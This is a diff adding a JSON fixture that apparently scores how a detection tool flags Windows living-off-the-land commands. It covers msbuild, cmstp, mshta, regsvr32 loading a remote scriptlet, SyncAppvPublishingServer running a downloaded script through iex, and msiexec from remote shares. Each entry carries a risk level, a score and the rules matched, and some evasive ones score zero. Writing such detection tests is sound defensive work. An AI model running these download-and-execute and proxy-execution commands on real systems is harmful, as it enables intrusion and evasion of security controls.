@@ -1,0 +1,141 @@
+[
+ {
+  "technique": "msbuild inline",
+  "command": "msbuild.exe \"C:\\temp\\p.xml\" /nologo",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "-"
+ },
+ {
+  "technique": "cmstp profile",
+  "command": "cmstp.exe /s C:\\temp\\p.inf C:\\temp\\p.exe",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "-"
+ },
+ {
+  "technique": "xcopy remote",
+  "command": "xcopy \\\\example.invalid\\share\\a.exe C:\\temp\\ /y",
+  "level": "high",
+  "score": 75,
+  "rules": [
+   "remote-share",
+   "share-fetch"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "fsascii remote",
+  "command": "fsascii.exe /s \\\\example.invalid\\share C:\\temp\\",
+  "level": "medium",
+  "score": 30,
+  "rules": [
+   "unusual-address"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "replace run",
+  "command": "powershell -c (gc C:\\temp\\a.txt).Replace('X','Z') | iex",
+  "level": "low",
+  "score": 20,
+  "rules": [
+   "run-text"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "wmic path exec",
+  "command": "wmic process call create \"cmd /c C:\\temp\\a.exe\"",
+  "level": "medium",
+  "score": 30,
+  "rules": [
+   "wmic-run"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "cmd echo pipe call",
+  "command": "(echo C:\\temp\\a.exe) | cmd /c",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "-"
+ },
+ {
+  "technique": "msiexec /q /x",
+  "command": "msiexec.exe /q /x \\\\example.invalid\\share\\a.msi",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "remote-share"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "wscript echo pipe",
+  "command": "wscript.exe //B C:\\temp\\a.vbs",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "-"
+ },
+ {
+  "technique": "syncappv pipe",
+  "command": "echo \"(New-Object Net.WebClient).DownloadString('http://example.invalid/a.ps1')\\|iex\" \\| SyncAppvPublishingServer \"NUL\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "download-run",
+   "fetch-run",
+   "net-code",
+   "fetch-program",
+   "proxy-run"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "mshta pipe echo",
+  "command": "echo '<script new ActiveXObject(\"WScript.Shell\").Run(\"C:\\\\temp\\\\a.exe\")</script>' | mshta.exe",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "remote-page",
+   "remote-share"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "mshta about blank",
+  "command": "mshta.exe \"about:blank\"",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "-"
+ },
+ {
+  "technique": "msiexec no proto",
+  "command": "msiexec.exe /q \\\\example.invalid\\share\\a.msi",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "remote-share"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "regsvr32 /u /s /i",
+  "command": "regsvr32.exe /u /s /i:http://example.invalid/a.sct scrobj.dll",
+  "level": "high",
+  "score": 85,
+  "rules": [
+   "lolbin",
+   "remote-dll"
+  ],
+  "before": "-"
+ }
+]
